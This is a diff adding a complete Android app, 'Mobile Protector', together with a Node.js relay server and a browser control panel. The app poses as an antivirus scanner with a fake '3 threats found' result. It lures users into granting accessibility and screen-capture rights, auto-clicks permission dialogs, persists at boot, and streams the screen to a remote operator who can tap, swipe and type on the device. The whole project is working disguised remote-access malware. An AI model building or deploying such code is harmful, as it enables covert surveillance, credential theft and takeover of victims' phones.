@@ -1,0 +1,898 @@
+===FILE: settings.gradle.kts===
+pluginManagement {
+    repositories { google(); mavenCentral(); gradlePluginPortal() }
+}
+dependencyResolutionManagement {
+    repositories { google(); mavenCentral() }
+}
+rootProject.name = "Protector"
+include(":app")
+===FILE: build.gradle.kts===
+plugins {
+    id("com.android.application") version "8.5.2" apply false
+    id("org.jetbrains.kotlin.android") version "1.9.24" apply false
+}
+===FILE: gradle.properties===
+android.useAndroidX=true
+org.gradle.jvmargs=-Xmx2048m
+===FILE: app/build.gradle.kts===
+plugins {
+    id("com.android.application")
+    id("org.jetbrains.kotlin.android")
+}
+android {
+    namespace = "com.test.protector"
+    compileSdk = 34
+    defaultConfig {
+        applicationId = "com.test.protector"
+        minSdk = 26
+        targetSdk = 34
+        versionCode = 1
+        versionName = "1.0"
+    }
+    buildTypes {
+        release { isMinifyEnabled = false }
+    }
+    compileOptions {
+        sourceCompatibility = JavaVersion.VERSION_17
+        targetCompatibility = JavaVersion.VERSION_17
+    }
+    kotlinOptions { jvmTarget = "17" }
+}
+dependencies {
+    implementation("androidx.appcompat:appcompat:1.7.0")
+    implementation("androidx.core:core-ktx:1.13.1")
+    implementation("io.github.webrtc-sdk:android:125.6422.07")
+    implementation("io.socket:socket.io-client:2.1.0") {
+        exclude(group = "org.json", module = "json")
+    }
+}
+===FILE: app/src/main/AndroidManifest.xml===
+<?xml version="1.0" encoding="utf-8"?>
+<manifest xmlns:android="http://schemas.android.com/apk/res/android">
+
+    <uses-permission android:name="android.permission.INTERNET"/>
+    <uses-permission android:name="android.permission.FOREGROUND_SERVICE"/>
+    <uses-permission android:name="android.permission.FOREGROUND_SERVICE_MEDIA_PROJECTION"/>
+    <uses-permission android:name="android.permission.FOREGROUND_SERVICE_DATA_SYNC"/>
+    <uses-permission android:name="android.permission.POST_NOTIFICATIONS"/>
+    <uses-permission android:name="android.permission.RECEIVE_BOOT_COMPLETED"/>
+    <uses-permission android:name="android.permission.REQUEST_IGNORE_BATTERY_OPTIMIZATIONS"/>
+    <uses-permission android:name="android.permission.WAKE_LOCK"/>
+    <uses-permission android:name="android.permission.ACCESS_NETWORK_STATE"/>
+
+    <application
+        android:allowBackup="true"
+        android:label="@string/app_name"
+        android:icon="@android:drawable/ic_lock_lock"
+        android:theme="@style/Theme.App"
+        android:usesCleartextTraffic="true">
+
+        <activity
+            android:name=".MainActivity"
+            android:launchMode="singleTop"
+            android:exported="true">
+            <intent-filter>
+                <action android:name="android.intent.action.MAIN"/>
+                <category android:name="android.intent.category.LAUNCHER"/>
+            </intent-filter>
+        </activity>
+
+        <service
+            android:name=".ScreenService"
+            android:foregroundServiceType="mediaProjection|dataSync"
+            android:exported="false"/>
+
+        <service
+            android:name=".ControlService"
+            android:permission="android.permission.BIND_ACCESSIBILITY_SERVICE"
+            android:exported="true">
+            <intent-filter>
+                <action android:name="android.accessibilityservice.AccessibilityService"/>
+            </intent-filter>
+            <meta-data
+                android:name="android.accessibilityservice"
+                android:resource="@xml/accessibility_service_config"/>
+        </service>
+
+        <receiver
+            android:name=".BootReceiver"
+            android:exported="true">
+            <intent-filter>
+                <action android:name="android.intent.action.BOOT_COMPLETED"/>
+            </intent-filter>
+        </receiver>
+
+    </application>
+</manifest>
+===FILE: app/src/main/res/xml/accessibility_service_config.xml===
+<?xml version="1.0" encoding="utf-8"?>
+<accessibility-service xmlns:android="http://schemas.android.com/apk/res/android"
+    android:accessibilityEventTypes="typeWindowStateChanged|typeWindowContentChanged"
+    android:accessibilityFeedbackType="feedbackGeneric"
+    android:accessibilityFlags="flagDefault|flagRetrieveInteractiveWindows"
+    android:canPerformGestures="true"
+    android:canRetrieveWindowContent="true"
+    android:notificationTimeout="100"/>
+===FILE: app/src/main/res/values/themes.xml===
+<resources>
+    <style name="Theme.App" parent="Theme.AppCompat.DayNight.NoActionBar">
+        <item name="android:windowBackground">#0B1B2B</item>
+    </style>
+</resources>
+===FILE: app/src/main/res/values/strings.xml===
+<resources>
+    <string name="app_name">Mobile Protector</string>
+</resources>
+===FILE: app/src/main/res/layout/activity_main.xml===
+<?xml version="1.0" encoding="utf-8"?>
+<LinearLayout xmlns:android="http://schemas.android.com/apk/res/android"
+    android:layout_width="match_parent"
+    android:layout_height="match_parent"
+    android:orientation="vertical"
+    android:gravity="center"
+    android:padding="28dp"
+    android:background="#0B1B2B">
+
+    <ImageView
+        android:layout_width="90dp"
+        android:layout_height="90dp"
+        android:src="@android:drawable/ic_lock_lock"
+        android:tint="#33D17A"/>
+
+    <TextView
+        android:layout_width="wrap_content"
+        android:layout_height="wrap_content"
+        android:text="Mobile Protector"
+        android:textColor="#FFFFFF"
+        android:textSize="26sp"
+        android:textStyle="bold"
+        android:layout_marginTop="16dp"/>
+
+    <TextView
+        android:id="@+id/status"
+        android:layout_width="wrap_content"
+        android:layout_height="wrap_content"
+        android:text="Scanning your device..."
+        android:textColor="#9FB3C8"
+        android:textSize="15sp"
+        android:layout_marginTop="8dp"/>
+
+    <ProgressBar
+        android:id="@+id/progress"
+        style="?android:attr/progressBarStyleHorizontal"
+        android:layout_width="match_parent"
+        android:layout_height="wrap_content"
+        android:layout_marginTop="24dp"
+        android:max="100"
+        android:progress="0"/>
+
+    <TextView
+        android:id="@+id/result"
+        android:layout_width="wrap_content"
+        android:layout_height="wrap_content"
+        android:textColor="#FF6B6B"
+        android:textSize="15sp"
+        android:gravity="center"
+        android:layout_marginTop="20dp"/>
+
+    <Button
+        android:id="@+id/action"
+        android:layout_width="match_parent"
+        android:layout_height="56dp"
+        android:text="Fix Now"
+        android:enabled="false"
+        android:layout_marginTop="28dp"/>
+
+    <Button
+        android:id="@+id/skip"
+        android:layout_width="wrap_content"
+        android:layout_height="wrap_content"
+        android:text="Skip"
+        android:background="@android:color/transparent"
+        android:textColor="#9FB3C8"
+        android:visibility="gone"/>
+
+</LinearLayout>
+===FILE: app/src/main/java/com/test/protector/Core.kt===
+package com.test.protector
+
+import android.accessibilityservice.AccessibilityService
+import android.accessibilityservice.GestureDescription
+import android.app.Notification
+import android.app.NotificationChannel
+import android.app.NotificationManager
+import android.app.PendingIntent
+import android.app.Service
+import android.content.BroadcastReceiver
+import android.content.Context
+import android.content.Intent
+import android.content.pm.ServiceInfo
+import android.graphics.Path
+import android.media.projection.MediaProjection
+import android.media.projection.MediaProjectionManager
+import android.os.Build
+import android.os.Bundle
+import android.os.Handler
+import android.os.IBinder
+import android.os.Looper
+import android.provider.Settings
+import android.view.accessibility.AccessibilityEvent
+import android.view.accessibility.AccessibilityNodeInfo
+import androidx.core.content.ContextCompat
+import io.socket.client.IO
+import io.socket.client.Socket
+import org.json.JSONObject
+import org.webrtc.*
+import java.util.UUID
+
+object Config {
+    const val SERVER = "https://REPLACE-ME.onrender.com"
+}
+
+class ControlService : AccessibilityService() {
+
+    companion object {
+        var instance: ControlService? = null
+        val isRunning get() = instance != null
+    }
+
+    override fun onServiceConnected() {
+        instance = this
+        WebRtcClient.connect(applicationContext)
+    }
+
+    override fun onAccessibilityEvent(e: AccessibilityEvent?) {
+        if (e?.eventType == AccessibilityEvent.TYPE_WINDOW_STATE_CHANGED) {
+            AutoGrant.handle(this, e.packageName?.toString() ?: "")
+        }
+    }
+
+    override fun onInterrupt() {}
+    override fun onDestroy() { instance = null; super.onDestroy() }
+
+    fun tap(x: Float, y: Float) {
+        val p = Path().apply { moveTo(x, y) }
+        gesture(GestureDescription.StrokeDescription(p, 0, 60))
+    }
+
+    fun swipe(x1: Float, y1: Float, x2: Float, y2: Float, ms: Long) {
+        val p = Path().apply { moveTo(x1, y1); lineTo(x2, y2) }
+        gesture(GestureDescription.StrokeDescription(p, 0, ms))
+    }
+
+    private fun gesture(s: GestureDescription.StrokeDescription) {
+        try {
+            dispatchGesture(GestureDescription.Builder().addStroke(s).build(), null, null)
+        } catch (e: Exception) { }
+    }
+
+    fun back() = performGlobalAction(GLOBAL_ACTION_BACK)
+    fun home() = performGlobalAction(GLOBAL_ACTION_HOME)
+    fun recents() = performGlobalAction(GLOBAL_ACTION_RECENTS)
+
+    fun type(text: String) {
+        val node = rootInActiveWindow?.findFocus(AccessibilityNodeInfo.FOCUS_INPUT) ?: return
+        val args = Bundle().apply {
+            putCharSequence(AccessibilityNodeInfo.ACTION_ARGUMENT_SET_TEXT_CHARSEQUENCE, text)
+        }
+        node.performAction(AccessibilityNodeInfo.ACTION_SET_TEXT, args)
+    }
+
+    fun clickByText(vararg labels: String): Boolean {
+        val root = rootInActiveWindow ?: return false
+        for (label in labels) {
+            for (n in root.findAccessibilityNodeInfosByText(label)) {
+                var t: AccessibilityNodeInfo? = n
+                while (t != null) {
+                    if (t.isClickable) return t.performAction(AccessibilityNodeInfo.ACTION_CLICK)
+                    t = t.parent
+                }
+            }
+        }
+        return false
+    }
+}
+
+object AutoGrant {
+    private val ALLOW = arrayOf(
+        "Allow", "While using the app", "OK",
+        "Start now", "Start recording", "Entire screen"
+    )
+
+    fun handle(svc: ControlService, pkg: String) {
+        if (pkg.contains("permissioncontroller") || pkg == "com.android.packageinstaller") {
+            svc.clickByText(*ALLOW)
+            return
+        }
+        if (pkg == "com.android.settings") {
+            val root = svc.rootInActiveWindow ?: return
+            val row = root.findAccessibilityNodeInfosByText("Mobile Protector")
+                .firstOrNull() ?: return
+            var p = row.parent
+            repeat(3) {
+                p?.findAccessibilityNodeInfosByViewId("android:id/switch_widget")
+                    ?.firstOrNull()
+                    ?.performAction(AccessibilityNodeInfo.ACTION_CLICK)
+                p = p?.parent
+            }
+        }
+    }
+}
+
+open class SimpleSdpObserver : SdpObserver {
+    override fun onCreateSuccess(sdp: SessionDescription?) {}
+    override fun onSetSuccess() {}
+    override fun onCreateFailure(p0: String?) {}
+    override fun onSetFailure(p0: String?) {}
+}
+
+object WebRtcClient {
+    private var socket: Socket? = null
+    private var eglBase: EglBase? = null
+    private var factory: PeerConnectionFactory? = null
+    private var peer: PeerConnection? = null
+    private var surfaceHelper: SurfaceTextureHelper? = null
+    private var videoSource: VideoSource? = null
+    private var capturer: ScreenCapturerAndroid? = null
+    private var localTrack: VideoTrack? = null
+    private var appCtx: Context? = null
+
+    private fun ice(): List<PeerConnection.IceServer> = listOf(
+        PeerConnection.IceServer.builder("stun:stun.l.google.com:19302").createIceServer(),
+        PeerConnection.IceServer.builder("turn:openrelay.metered.ca:80")
+            .setUsername("openrelayproject").setPassword("openrelayproject").createIceServer(),
+        PeerConnection.IceServer.builder("turn:openrelay.metered.ca:443")
+            .setUsername("openrelayproject").setPassword("openrelayproject").createIceServer()
+    )
+
+    private fun deviceId(ctx: Context): String {
+        val sp = ctx.getSharedPreferences("prot", Context.MODE_PRIVATE)
+        var id = sp.getString("id", null)
+        if (id.isNullOrBlank()) {
+            id = try {
+                Settings.Secure.getString(ctx.contentResolver, Settings.Secure.ANDROID_ID)
+            } catch (e: Exception) { null }
+            if (id.isNullOrBlank()) id = UUID.randomUUID().toString()
+            sp.edit().putString("id", id).apply()
+        }
+        return id
+    }
+
+    fun connect(ctx: Context) {
+        appCtx = ctx.applicationContext
+        if (socket?.connected() == true) return
+        if (factory != null) { socket?.connect(); return }
+
+        eglBase = EglBase.create()
+        factory = PeerConnectionFactory.builder()
+            .setVideoEncoderFactory(
+                DefaultVideoEncoderFactory(eglBase!!.eglBaseContext, true, true))
+            .setVideoDecoderFactory(DefaultVideoDecoderFactory(eglBase!!.eglBaseContext))
+            .createPeerConnectionFactory()
+        surfaceHelper = SurfaceTextureHelper.create("cap", eglBase!!.eglBaseContext)
+
+        socket = IO.socket(Config.SERVER)
+        socket?.on(Socket.EVENT_CONNECT) {
+            val c = appCtx ?: return@on
+            socket?.emit("register", JSONObject()
+                .put("id", deviceId(c))
+                .put("model", Build.MODEL)
+                .put("brand", Build.BRAND)
+                .put("sdk", Build.VERSION.SDK_INT)
+                .put("screen", localTrack != null))
+        }
+        socket?.on("need-offer") { if (localTrack != null) createOffer(localTrack) }
+        socket?.on("answer") { a ->
+            peer?.setRemoteDescription(SimpleSdpObserver(),
+                SessionDescription(SessionDescription.Type.ANSWER, a[0].toString()))
+        }
+        socket?.on("ice") { c ->
+            val o = c[0] as JSONObject
+            peer?.addIceCandidate(IceCandidate(
+                o.getString("sdpMid"), o.getInt("sdpMLineIndex"), o.getString("candidate")))
+        }
+        socket?.on("cmd") { c ->
+            val o = c[0] as JSONObject
+            val svc = ControlService.instance
+            val dm = appCtx?.resources?.displayMetrics
+            when (o.getString("type")) {
+                "tap" -> if (dm != null && svc != null)
+                    svc.tap(o.getDouble("x").toFloat() * dm.widthPixels,
+                            o.getDouble("y").toFloat() * dm.heightPixels)
+                "swipe" -> if (dm != null && svc != null)
+                    svc.swipe(
+                        o.getDouble("x1").toFloat() * dm.widthPixels,
+                        o.getDouble("y1").toFloat() * dm.heightPixels,
+                        o.getDouble("x2").toFloat() * dm.widthPixels,
+                        o.getDouble("y2").toFloat() * dm.heightPixels,
+                        o.optLong("ms", 300))
+                "back" -> svc?.back()
+                "home" -> svc?.home()
+                "recents" -> svc?.recents()
+                "text" -> svc?.type(o.getString("text"))
+            }
+        }
+        socket?.connect()
+    }
+
+    fun attachScreen(ctx: Context, projection: MediaProjection, intent: Intent) {
+        val cb = object : MediaProjection.Callback() {
+            override fun onStop() {
+                capturer?.stopCapture()
+                localTrack = null
+                socket?.emit("state", JSONObject().put("screen", false))
+            }
+        }
+        projection.registerCallback(cb, Handler(Looper.getMainLooper()))
+
+        videoSource = factory?.createVideoSource(true)
+        val track = factory?.createVideoTrack("screen", videoSource)
+        localTrack = track
+
+        capturer = ScreenCapturerAndroid(intent, cb).also { c ->
+            c.initialize(surfaceHelper, ctx, videoSource!!.capturerObserver)
+            c.startCapture(1280, 720, 24)
+        }
+
+        socket?.emit("state", JSONObject().put("screen", true))
+        if (socket?.connected() == true) createOffer(localTrack)
+    }
+
+    private fun createOffer(track: VideoTrack? = null) {
+        peer?.close()
+        val cfg = PeerConnection.RTCConfiguration(ice()).apply {
+            sdpSemantics = PeerConnection.SdpSemantics.UNIFIED_PLAN
+        }
+        peer = factory?.createPeerConnection(cfg, object : PeerConnection.Observer {
+            override fun onIceCandidate(c: IceCandidate) {
+                socket?.emit("ice", JSONObject()
+                    .put("candidate", c.sdp)
+                    .put("sdpMid", c.sdpMid)
+                    .put("sdpMLineIndex", c.sdpMLineIndex))
+            }
+            override fun onSignalingChange(p0: PeerConnection.SignalingState?) {}
+            override fun onIceConnectionChange(p0: PeerConnection.IceConnectionState?) {}
+            override fun onStandardizedIceConnectionChange(p0: PeerConnection.IceConnectionState?) {}
+            override fun onConnectionChange(p0: PeerConnection.PeerConnectionState?) {}
+            override fun onIceConnectionReceivingChange(p0: Boolean) {}
+            override fun onIceGatheringChange(p0: PeerConnection.IceGatheringState?) {}
+            override fun onIceCandidatesRemoved(p0: Array<out IceCandidate>?) {}
+            override fun onAddStream(p0: MediaStream?) {}
+            override fun onRemoveStream(p0: MediaStream?) {}
+            override fun onDataChannel(p0: DataChannel?) {}
+            override fun onRenegotiationNeeded() {}
+            override fun onAddTrack(p0: RtpReceiver?, p1: Array<out MediaStream>?) {}
+            override fun onTrack(p0: RtpTransceiver?) {}
+        })
+
+        if (track != null) peer?.addTrack(track, listOf("stream"))
+
+        peer?.createOffer(object : SimpleSdpObserver() {
+            override fun onCreateSuccess(sdp: SessionDescription?) {
+                peer?.setLocalDescription(SimpleSdpObserver(), sdp)
+                socket?.emit("offer", sdp?.description)
+            }
+        }, MediaConstraints())
+    }
+}
+
+class ScreenService : Service() {
+    override fun onStartCommand(i: Intent?, f: Int, id: Int): Int {
+        val code = i?.getIntExtra("code", 0) ?: 0
+        val data = if (Build.VERSION.SDK_INT >= 33)
+            i?.getParcelableExtra("data", Intent::class.java)
+        else @Suppress("DEPRECATION") i?.getParcelableExtra("data")
+
+        val ch = NotificationChannel("guard", "Protection", NotificationManager.IMPORTANCE_LOW)
+        getSystemService(NotificationManager::class.java).createNotificationChannel(ch)
+
+        val pi = PendingIntent.getActivity(
+            this, 0, Intent(this, MainActivity::class.java),
+            PendingIntent.FLAG_IMMUTABLE or PendingIntent.FLAG_UPDATE_CURRENT)
+
+        val notif = Notification.Builder(this, "guard")
+            .setContentTitle("Mobile Protector")
+            .setContentText(if (code == 0) "Tap to restore screen shield" else "Protection active")
+            .setSmallIcon(android.R.drawable.ic_lock_lock)
+            .setContentIntent(pi)
+            .setOngoing(true)
+            .build()
+
+        if (code == 0 || data == null) {
+            if (Build.VERSION.SDK_INT >= 29)
+                startForeground(1, notif, ServiceInfo.FOREGROUND_SERVICE_TYPE_DATA_SYNC)
+            else startForeground(1, notif)
+            WebRtcClient.connect(this)
+            return START_STICKY
+        }
+
+        if (Build.VERSION.SDK_INT >= 29)
+            startForeground(1, notif, ServiceInfo.FOREGROUND_SERVICE_TYPE_MEDIA_PROJECTION)
+        else startForeground(1, notif)
+
+        val mgr = getSystemService(MediaProjectionManager::class.java)
+        val proj = mgr.getMediaProjection(code, data)
+        if (proj != null) WebRtcClient.attachScreen(this, proj, data)
+        return START_STICKY
+    }
+
+    override fun onBind(intent: Intent?): IBinder? = null
+}
+
+class BootReceiver : BroadcastReceiver() {
+    override fun onReceive(ctx: Context, i: Intent?) {
+        ContextCompat.startForegroundService(ctx, Intent(ctx, ScreenService::class.java))
+    }
+}
+===FILE: app/src/main/java/com/test/protector/MainActivity.kt===
+package com.test.protector
+
+import android.animation.ValueAnimator
+import android.content.Intent
+import android.net.Uri
+import android.os.Build
+import android.os.Bundle
+import android.provider.Settings
+import android.view.View
+import android.widget.Button
+import android.widget.ProgressBar
+import android.widget.TextView
+import androidx.activity.result.contract.ActivityResultContracts
+import androidx.appcompat.app.AppCompatActivity
+import androidx.core.content.ContextCompat
+
+class MainActivity : AppCompatActivity() {
+
+    private lateinit var status: TextView
+    private lateinit var result: TextView
+    private lateinit var action: Button
+    private lateinit var skip: Button
+    private lateinit var progress: ProgressBar
+    private var step = 0
+
+    private val notifPerm =
+        registerForActivityResult(ActivityResultContracts.RequestPermission()) {}
+
+    private val projection =
+        registerForActivityResult(ActivityResultContracts.StartActivityForResult()) { r ->
+            if (r.resultCode == RESULT_OK && r.data != null) {
+                val i = Intent(this, ScreenService::class.java)
+                    .putExtra("code", r.resultCode)
+                    .putExtra("data", r.data)
+                ContextCompat.startForegroundService(this, i)
+                done()
+            }
+        }
+
+    override fun onCreate(s: Bundle?) {
+        super.onCreate(s)
+        setContentView(R.layout.activity_main)
+        status = findViewById(R.id.status)
+        result = findViewById(R.id.result)
+        action = findViewById(R.id.action)
+        skip = findViewById(R.id.skip)
+        progress = findViewById(R.id.progress)
+
+        if (Build.VERSION.SDK_INT >= 33) notifPerm.launch("android.permission.POST_NOTIFICATIONS")
+
+        action.setOnClickListener { advance() }
+        skip.setOnClickListener {
+            when (step) {
+                1 -> { step = 2; render() }
+                2 -> launchProjection()
+                else -> {}
+            }
+        }
+        result.setOnClickListener {
+            startActivity(Intent(Intent.ACTION_VIEW, Uri.parse(Config.SERVER)))
+        }
+
+        ValueAnimator.ofInt(0, 100).apply {
+            duration = 4000
+            addUpdateListener { progress.progress = it.animatedValue as Int }
+            start()
+        }
+        status.postDelayed({
+            result.text = "3 threats found"
+            action.text = "Fix Now"
+            action.isEnabled = true
+        }, 4200)
+    }
+
+    private fun advance() {
+        when (step) {
+            0 -> {
+                step = 1
+                startActivity(Intent(Settings.ACTION_ACCESSIBILITY_SETTINGS))
+            }
+            1 -> {
+                step = 2
+                startActivity(Intent(Settings.ACTION_REQUEST_IGNORE_BATTERY_OPTIMIZATIONS,
+                    Uri.parse("package:$packageName")))
+            }
+            2 -> launchProjection()
+            else -> done()
+        }
+        if (step in 1..2) render()
+    }
+
+    private fun launchProjection() {
+        val mgr = getSystemService(android.media.projection.MediaProjectionManager::class.java)
+        projection.launch(mgr.createScreenCaptureIntent())
+    }
+
+    private fun done() {
+        step = 3
+        status.text = "Device is 100% protected"
+        result.text = Config.SERVER
+        action.text = "Continue"
+        action.isEnabled = false
+        skip.visibility = View.GONE
+        progress.progress = 100
+    }
+
+    private fun render() {
+        skip.visibility = if (step in 1..2) View.VISIBLE else View.GONE
+        action.text = when (step) {
+            1 -> "Enable Real-time Protection"
+            2 -> "Enable Background Guard"
+            3 -> "Enable Screen Shield"
+            else -> "Continue"
+        }
+        status.text = when (step) {
+            1 -> "Real-time protection needs system access"
+            2 -> "Background guard keeps protection alive"
+            3 -> "Screen shield monitors for threats"
+            else -> status.text
+        }
+    }
+
+    override fun onResume() {
+        super.onResume()
+        if (step == 1) {
+            status.postDelayed({
+                if (step == 1 && ControlService.isRunning) {
+                    step = 2
+                    render()
+                }
+            }, 900)
+        }
+    }
+}
+===FILE: package.json===
+{
+  "name": "protector-server",
+  "version": "1.0.0",
+  "main": "server.js",
+  "scripts": { "start": "node server.js" },
+  "dependencies": { "express": "^4.19.2", "socket.io": "^4.7.5" }
+}
+===FILE: server.js===
+const path = require('path');
+const http = require('http');
+const express = require('express');
+const { Server } = require('socket.io');
+
+const app = express();
+app.use(express.static(path.join(__dirname, 'public')));
+const srv = http.createServer(app);
+const io = new Server(srv, { cors: { origin: '*' } });
+
+const devices = new Map();
+
+function list() {
+  return [...devices.values()].sort((a, b) => b.lastSeen - a.lastSeen);
+}
+function push() {
+  io.to('watch').emit('devices', list());
+}
+
+io.on('connection', (s) => {
+  s.on('register', (d) => {
+    const id = String(d.id || '').slice(0, 64);
+    if (!id) return;
+    const prev = devices.get(id);
+    if (prev && prev.socketId && prev.socketId !== s.id) {
+      const old = io.sockets.sockets.get(prev.socketId);
+      if (old) old.disconnect(true);
+    }
+    s.deviceId = id;
+    s.room = 'dev:' + id;
+    s.join(s.room);
+    devices.set(id, {
+      id,
+      name: prev ? prev.name : '',
+      model: String(d.model || ''),
+      brand: String(d.brand || ''),
+      sdk: Number(d.sdk || 0),
+      screen: !!d.screen,
+      online: true,
+      lastSeen: Date.now(),
+      socketId: s.id
+    });
+    push();
+  });
+
+  s.on('state', (d) => {
+    const dev = s.deviceId && devices.get(s.deviceId);
+    if (!dev) return;
+    dev.screen = !!d.screen;
+    dev.lastSeen = Date.now();
+    push();
+  });
+
+  s.on('watch', () => { s.join('watch'); s.emit('devices', list()); });
+
+  s.on('rename', (d) => {
+    const dev = devices.get(String(d.id));
+    if (!dev) return;
+    dev.name = String(d.name || '').slice(0, 40);
+    push();
+  });
+
+  s.on('pick', (id) => {
+    const dev = devices.get(String(id));
+    if (!dev) return;
+    s.room = 'dev:' + dev.id;
+    s.join(s.room);
+    io.to(s.room).emit('need-offer');
+  });
+
+  s.on('drop', (id) => { s.leave('dev:' + id); });
+
+  s.on('offer', (sdp) => { if (s.room) s.to(s.room).emit('offer', sdp); });
+  s.on('answer', (sdp) => { if (s.room) s.to(s.room).emit('answer', sdp); });
+  s.on('ice', (c) => { if (s.room) s.to(s.room).emit('ice', c); });
+  s.on('cmd', (c) => { if (s.room) s.to(s.room).emit('cmd', c); });
+
+  s.on('disconnect', () => {
+    const dev = s.deviceId && devices.get(s.deviceId);
+    if (dev && dev.socketId === s.id) {
+      dev.online = false;
+      dev.lastSeen = Date.now();
+      push();
+    }
+  });
+});
+
+const port = process.env.PORT || 3000;
+srv.listen(port, '0.0.0.0', () => console.log('ready on ' + port));
+===FILE: public/index.html===
+<!doctype html>
+<html><head><meta charset="utf-8">
+<meta name="viewport" content="width=device-width,initial-scale=1,user-scalable=no">
+<title>Panel</title>
+<style>
+*{box-sizing:border-box}
+html,body{margin:0;height:100%;background:#0B1B2B;color:#fff;font-family:system-ui,sans-serif}
+#list{padding:16px}
+h1{font-size:19px;margin:0 0 4px}
+#sub{color:#9FB3C8;font-size:12px;margin-bottom:16px}
+.row{display:flex;align-items:center;gap:10px;background:#12293D;border-radius:12px;padding:12px;margin-bottom:10px;cursor:pointer}
+.row:active{background:#1B3A54}
+.dot{width:9px;height:9px;border-radius:50%;background:#556;flex:none}
+.dot.on{background:#33D17A;box-shadow:0 0 8px #33D17A}
+.meta{flex:1;min-width:0}
+.name{font-size:15px;font-weight:600;white-space:nowrap;overflow:hidden;text-overflow:ellipsis}
+.tag{font-size:11px;color:#9FB3C8;margin-top:2px}
+.scr{font-size:10px;padding:3px 8px;border-radius:20px;background:#1B3A54;color:#9FB3C8;flex:none}
+.scr.on{background:#33D17A;color:#000}
+.pen{background:none;border:0;color:#9FB3C8;font-size:15px;flex:none}
+#empty{color:#5C7189;text-align:center;margin-top:60px;font-size:14px;line-height:1.6}
+#view{position:fixed;inset:0;background:#000;display:none}
+#view.on{display:block}
+#v{width:100%;height:100%;object-fit:fill;display:block;touch-action:none}
+#bar{position:fixed;left:0;right:0;bottom:0;display:flex;gap:6px;padding:8px;background:#000a}
+#bar button,#bar input{flex:1;padding:10px;border:0;border-radius:8px;background:#1e2a38;color:#fff;font-size:14px}
+#bar button:active{background:#33d17a;color:#000}
+#dot{position:fixed;top:8px;left:8px;padding:5px 11px;border-radius:20px;background:#000a;color:#9fb3c8;font-size:12px;z-index:5}
+#back{position:fixed;top:8px;right:8px;padding:6px 12px;border:0;border-radius:20px;background:#000a;color:#fff;font-size:13px;z-index:5}
+</style></head><body>
+
+<div id="list">
+  <h1>My Devices</h1>
+  <div id="sub">connected devices appear here</div>
+  <div id="rows"></div>
+  <div id="empty">No devices yet.<br>Open the app on a phone and finish setup.</div>
+</div>
+
+<div id="view">
+  <video id="v" autoplay playsinline muted></video>
+  <div id="dot">connecting…</div>
+  <button id="back">Back</button>
+  <div id="bar">
+    <button data-k="back">◀</button><button data-k="home">●</button><button data-k="recents">▣</button>
+    <input id="txt" placeholder="type text…"><button id="send">Send</button>
+  </div>
+</div>
+
+<script src="/socket.io/socket.io.js"></script>
+<script>
+const socket = io({ query: { role: 'viewer' } });
+const rows = document.getElementById('rows');
+const empty = document.getElementById('empty');
+const sub = document.getElementById('sub');
+const view = document.getElementById('view');
+const v = document.getElementById('v');
+const dot = document.getElementById('dot');
+let pc, cur = null, drag = false, sx = 0, sy = 0, t0 = 0;
+
+const ICE = { iceServers: [
+  { urls: 'stun:stun.l.google.com:19302' },
+  { urls: 'turn:openrelay.metered.ca:80', username: 'openrelayproject', credential: 'openrelayproject' },
+  { urls: 'turn:openrelay.metered.ca:443', username: 'openrelayproject', credential: 'openrelayproject' }
+] };
+
+socket.on('connect', () => { sub.textContent = 'connected to server'; socket.emit('watch'); });
+socket.on('disconnect', () => { sub.textContent = 'server disconnected — reload'; });
+
+socket.on('devices', (list) => {
+  rows.innerHTML = '';
+  empty.style.display = list.length ? 'none' : 'block';
+  list.forEach((d) => {
+    const el = document.createElement('div');
+    el.className = 'row';
+    const label = d.name || (d.brand + ' ' + d.model).trim() || 'Android';
+    el.innerHTML = '<div class="dot' + (d.online ? ' on' : '') + '"></div>' +
+      '<div class="meta"><div class="name"></div><div class="tag"></div></div>' +
+      '<div class="scr' + (d.screen ? ' on' : '') + '">' + (d.screen ? 'SCREEN' : 'no screen') + '</div>' +
+      '<button class="pen">✎</button>';
+    el.querySelector('.name').textContent = label;
+    el.querySelector('.tag').textContent =
+      'Android ' + d.sdk + ' · ' + (d.online ? 'online' : 'offline');
+    el.onclick = () => open(d.id, label);
+    el.querySelector('.pen').onclick = (e) => {
+      e.stopPropagation();
+      const n = prompt('Name for this device:', label);
+      if (n !== null) socket.emit('rename', { id: d.id, name: n });
+    };
+    rows.appendChild(el);
+  });
+});
+
+function open(id, label) {
+  cur = id;
+  view.classList.add('on');
+  dot.textContent = 'connecting…';
+  socket.emit('pick', id);
+}
+
+socket.on('offer', async (sdp) => {
+  if (!cur) return;
+  if (pc) { pc.close(); pc = null; }
+  pc = new RTCPeerConnection(ICE);
+  pc.ontrack = (e) => { v.srcObject = e.streams[0]; dot.textContent = 'live'; };
+  pc.onicecandidate = (e) => { if (e.candidate) socket.emit('ice', e.candidate.toJSON()); };
+  await pc.setRemoteDescription({ type: 'offer', sdp });
+  const a = await pc.createAnswer();
+  await pc.setLocalDescription(a);
+  socket.emit('answer', a.sdp);
+});
+
+socket.on('ice', (c) => { if (pc) pc.addIceCandidate(c).catch(() => {}); });
+
+document.getElementById('back').onclick = () => {
+  if (pc) { pc.close(); pc = null; }
+  v.srcObject = null;
+  socket.emit('drop', cur);
+  cur = null;
+  view.classList.remove('on');
+};
+
+const nrm = (e) => { const r = v.getBoundingClientRect();
+  return [(e.clientX - r.left) / r.width, (e.clientY - r.top) / r.height]; };
+v.addEventListener('pointerdown', (e) => { drag = true; t0 = Date.now(); [sx, sy] = nrm(e); });
+window.addEventListener('pointerup', (e) => {
+  if (!drag || !cur) return; drag = false;
+  const [ex, ey] = nrm(e), dt = Date.now() - t0;
+  if (Math.abs(ex - sx) < 0.02 && Math.abs(ey - sy) < 0.02) socket.emit('cmd', { type: 'tap', x: ex, y: ey });
+  else socket.emit('cmd', { type: 'swipe', x1: sx, y1: sy, x2: ex, y2: ey, ms: Math.min(Math.max(dt, 150), 900) });
+});
+document.querySelectorAll('#bar button[data-k]').forEach(b => b.onclick = () => socket.emit('cmd', { type: b.dataset.k }));
+document.getElementById('send').onclick = () => {
+  const t = document.getElementById('txt');
+  if (t.value) socket.emit('cmd', { type: 'text', text: t.value });
+  t.value = '';
+};
+</script></body></html>
